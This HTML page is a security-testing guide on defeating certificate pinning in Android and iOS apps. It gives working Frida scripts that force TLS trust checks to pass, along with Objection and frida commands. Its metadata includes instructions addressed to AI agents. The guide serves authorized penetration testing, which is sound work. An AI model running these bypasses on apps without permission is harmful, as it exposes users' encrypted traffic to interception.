@@ -1,0 +1,254 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Mobile App Certificate Pinning Bypass | risks.dev</title>
+<meta name="description" content="Bypasses SSL/TLS certificate pinning implementations in Android and iOS applications to enable traffic interception during authorized security...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-mobile-app-certificate-pinning-bypass">
+<meta property="og:title" content="Performing Mobile App Certificate Pinning Bypass | risks.dev">
+<meta property="og:description" content="Bypasses SSL/TLS certificate pinning implementations in Android and iOS applications to enable traffic interception during authorized security...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-mobile-app-certificate-pinning-bypass">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/mobile-security">Mobile security</a></nav>
+<h1>Performing Mobile App Certificate Pinning Bypass</h1>
+<p class="lead">Bypasses SSL/TLS certificate pinning implementations in Android and iOS applications to enable traffic interception during authorized security assessments. Covers OkHttp, TrustManager, NSURLSession, and third-party pinning library bypass techniques using Frida, Objection, and custom scripts. Activates for requests involving certificate pinning bypass, SSL pinning defeat, mobile TLS interception, or proxy-resistant app testing.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-pitfalls">Common Pitfalls</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<p>Use this skill when:</p>
+<ul>
+<li>Mobile app refuses connections through a proxy due to certificate pinning</li>
+<li>Performing authorized security testing requiring HTTPS traffic interception</li>
+<li>Assessing the strength and bypass difficulty of pinning implementations</li>
+<li>Evaluating defense-in-depth of mobile app network security</li>
+</ul>
+<p><strong>Do not use</strong> to bypass pinning on apps without explicit testing authorization.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Burp Suite configured as proxy with listener on all interfaces</li>
+<li>Rooted Android device or jailbroken iOS device</li>
+<li>Frida server running on target device</li>
+<li>Objection installed (<code>pip install objection</code>)</li>
+<li>Target app installed and reproducing the pinning behavior</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-pinning-implementation">Step 1: Identify Pinning Implementation</h3>
+<p><strong>Android pinning methods to identify:</strong></p>
+<pre tabindex="0"><code>1. Network Security Config (res/xml/network_security_config.xml)
+   &lt;pin-set&gt; with certificate hash pins
+
+2. OkHttp CertificatePinner
+   CertificatePinner.Builder().add(&quot;api.target.com&quot;, &quot;sha256/...&quot;)
+
+3. Custom TrustManager
+   X509TrustManager overrides in code
+
+4. Third-party libraries
+   - TrustKit
+   - Certificate Transparency checks</code></pre>
+<p><strong>iOS pinning methods:</strong></p>
+<pre tabindex="0"><code>1. NSURLSession delegate (URLSession:didReceiveChallenge:)
+2. ATS (App Transport Security) with custom trust evaluation
+3. TrustKit framework
+4. Alamofire ServerTrustPolicy
+5. Custom SecTrust evaluation</code></pre>
+<h3 id="s-step-2-bypass-with-objection-quickest-approach">Step 2: Bypass with Objection (Quickest Approach)</h3>
+<pre tabindex="0"><code># Android
+objection --gadget com.target.app explore
+android sslpinning disable
+
+# iOS
+objection --gadget com.target.app explore
+ios sslpinning disable</code></pre>
+<p>Objection hooks common pinning implementations including OkHttp CertificatePinner, TrustManagerImpl, NSURLSession delegate methods, and SecTrust evaluation.</p>
+<h3 id="s-step-3-bypass-with-custom-frida-scripts">Step 3: Bypass with Custom Frida Scripts</h3>
+<p><strong>Android - Universal SSL Pinning Bypass:</strong></p>
+<pre tabindex="0"><code>// android_ssl_bypass.js
+Java.perform(function() {
+    // Bypass TrustManagerImpl
+    var TrustManagerImpl = Java.use(&quot;com.android.org.conscrypt.TrustManagerImpl&quot;);
+    TrustManagerImpl.verifyChain.implementation = function(untrustedChain, trustAnchorChain,
+        host, clientAuth, ocspData, tlsSctData) {
+        console.log(&quot;[+] Bypassing TrustManagerImpl for: &quot; + host);
+        return untrustedChain;
+    };
+
+    // Bypass OkHttp3 CertificatePinner
+    try {
+        var CertificatePinner = Java.use(&quot;okhttp3.CertificatePinner&quot;);
+        CertificatePinner.check.overload(&quot;java.lang.String&quot;, &quot;java.util.List&quot;).implementation =
+            function(hostname, peerCertificates) {
+                console.log(&quot;[+] Bypassing OkHttp3 pinning for: &quot; + hostname);
+                return;
+            };
+    } catch(e) {}
+
+    // Bypass custom X509TrustManager
+    var X509TrustManager = Java.use(&quot;javax.net.ssl.X509TrustManager&quot;);
+    var TrustManager = Java.registerClass({
+        name: &quot;com.bypass.TrustManager&quot;,
+        implements: [X509TrustManager],
+        methods: {
+            checkClientTrusted: function(chain, authType) {},
+            checkServerTrusted: function(chain, authType) {},
+            getAcceptedIssuers: function() { return []; }
+        }
+    });
+
+    // Bypass SSLContext
+    var SSLContext = Java.use(&quot;javax.net.ssl.SSLContext&quot;);
+    SSLContext.init.overload(&quot;[Ljavax.net.ssl.KeyManager;&quot;,
+        &quot;[Ljavax.net.ssl.TrustManager;&quot;, &quot;java.security.SecureRandom&quot;).implementation =
+        function(km, tm, sr) {
+            console.log(&quot;[+] Replacing TrustManagers in SSLContext.init&quot;);
+            this.init(km, [TrustManager.$new()], sr);
+        };
+
+    // Bypass NetworkSecurityConfig (Android 7+)
+    try {
+        var NetworkSecurityConfig = Java.use(
+            &quot;android.security.net.config.NetworkSecurityConfig&quot;);
+        NetworkSecurityConfig.isCleartextTrafficPermitted.implementation = function() {
+            return true;
+        };
+    } catch(e) {}
+
+    console.log(&quot;[*] SSL pinning bypass loaded&quot;);
+});</code></pre>
+<pre tabindex="0"><code>frida -U -f com.target.app -l android_ssl_bypass.js --no-pause</code></pre>
+<p><strong>iOS - Universal SSL Pinning Bypass:</strong></p>
+<pre tabindex="0"><code>// ios_ssl_bypass.js
+if (ObjC.available) {
+    // Bypass NSURLSession delegate
+    var resolver = new ApiResolver(&quot;objc&quot;);
+    resolver.enumerateMatches(
+        &quot;-[* URLSession:didReceiveChallenge:completionHandler:]&quot;, {
+        onMatch: function(match) {
+            Interceptor.attach(match.address, {
+                onEnter: function(args) {
+                    var completionHandler = new ObjC.Block(args[4]);
+                    var NSURLSessionAuthChallengeUseCredential = 0;
+                    var trust = new ObjC.Object(args[3])
+                        .protectionSpace().serverTrust();
+                    var credential = ObjC.classes.NSURLCredential
+                        .credentialForTrust_(trust);
+                    completionHandler.invoke(NSURLSessionAuthChallengeUseCredential,
+                        credential);
+                }
+            });
+        },
+        onComplete: function() {}
+    });
+
+    // Bypass SecTrustEvaluate
+    var SecTrustEvaluateWithError = Module.findExportByName(
+        &quot;Security&quot;, &quot;SecTrustEvaluateWithError&quot;);
+    if (SecTrustEvaluateWithError) {
+        Interceptor.replace(SecTrustEvaluateWithError, new NativeCallback(
+            function(trust, error) {
+                return 1;  // Always return true
+            }, &quot;bool&quot;, [&quot;pointer&quot;, &quot;pointer&quot;]
+        ));
+    }
+
+    console.log(&quot;[*] iOS SSL pinning bypass loaded&quot;);
+}</code></pre>
+<h3 id="s-step-4-handle-advanced-pinning">Step 4: Handle Advanced Pinning</h3>
+<p>For apps using advanced pinning (TrustKit, custom binary checks):</p>
+<pre tabindex="0"><code># Identify the specific pinning library
+frida-trace -U -n TargetApp -m &quot;*[*Trust*]&quot; -m &quot;*[*Pin*]&quot; -m &quot;*[*SSL*]&quot; -m &quot;*[*Certificate*]&quot;
+
+# Hook the identified validation function
+# Custom Frida script targeting the specific implementation</code></pre>
+<h3 id="s-step-5-verify-bypass-success">Step 5: Verify Bypass Success</h3>
+<p>After applying the bypass:</p>
+<ol>
+<li>Configure device proxy to Burp Suite</li>
+<li>Open target app and navigate through authenticated flows</li>
+<li>Verify HTTPS traffic appears in Burp Suite HTTP History</li>
+<li>Check for any remaining pinned connections that are not captured</li>
+</ol>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Certificate Pinning</strong></td>
+<td>Restricting accepted server certificates to a known set, preventing MITM via rogue CA certificates</td>
+</tr>
+<tr>
+<td><strong>Public Key Pinning</strong></td>
+<td>Pinning the server&#39;s public key hash rather than the full certificate, surviving certificate rotation</td>
+</tr>
+<tr>
+<td><strong>Network Security Config</strong></td>
+<td>Android XML configuration for declaring trust anchors, pins, and cleartext policy per-domain</td>
+</tr>
+<tr>
+<td><strong>TrustKit</strong></td>
+<td>Open-source library implementing certificate pinning with reporting for both Android and iOS</td>
+</tr>
+<tr>
+<td><strong>HPKP Deprecation</strong></td>
+<td>HTTP Public Key Pinning header was deprecated in browsers but concept persists in mobile apps</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Objection</strong>: Pre-built pinning bypass for common libraries (OkHttp, NSURLSession, TrustKit)</li>
+<li><strong>Frida</strong>: Custom JavaScript hooks targeting specific pinning implementations</li>
+<li><strong>apktool</strong>: APK decompilation for identifying pinning in Network Security Config</li>
+<li><strong>SSLUnpinning (Xposed)</strong>: Xposed framework module for system-wide pinning bypass on Android</li>
+<li><strong>ssl-kill-switch2</strong>: iOS tweak for disabling SSL pinning system-wide on jailbroken devices</li>
+</ul>
+<h2 id="s-common-pitfalls">Common Pitfalls</h2>
+<ul>
+<li><strong>Certificate transparency</strong>: Some apps check CT logs in addition to pinning. May need to bypass CT verification separately.</li>
+<li><strong>Multi-layer pinning</strong>: Apps may implement pinning at multiple levels (OkHttp + custom TrustManager). Bypass all layers.</li>
+<li><strong>Binary-level pinning</strong>: Some apps validate certificates in native C/C++ code, which requires Interceptor.attach at native function addresses rather than Java/ObjC hooks.</li>
+<li><strong>Dynamic pinning updates</strong>: Apps using TrustKit or similar may fetch updated pins from a server. Monitor for pin rotation during testing.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/mobile-security">Mobile security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-mobile-app-certificate-pinning-bypass</code></li>
+<li>MITRE ATT&amp;CK: T1059, T1056, T1036, T1078, T1027</li>
+<li>NIST CSF: PR.PS-01, PR.AA-05, ID.RA-01, DE.CM-09</li>
+<li>Tools: <a href="/wiki/security-tools#t-objection">Objection</a>, <a href="/wiki/security-tools#t-frida">Frida</a>, <a href="/wiki/security-tools#t-apktool">apktool</a>, <a href="/wiki/security-tools#t-sslunpinning-xposed">SSLUnpinning (Xposed)</a>, <a href="/wiki/security-tools#t-ssl-kill-switch2">ssl-kill-switch2</a></li>
+<li><a href="/skills/performing-mobile-app-certificate-pinning-bypass/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/analyzing-ios-app-security-with-objection">Analyzing iOS App Security with Objection</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/reverse-engineering-ios-app-with-frida">Reverse Engineering iOS App with Frida</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-dynamic-analysis-of-android-app">Performing Dynamic Analysis of Android App</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-ios-app-security-assessment">Performing iOS App Security Assessment</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-mobile-malware-behavior">Detecting Mobile Malware Behavior</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
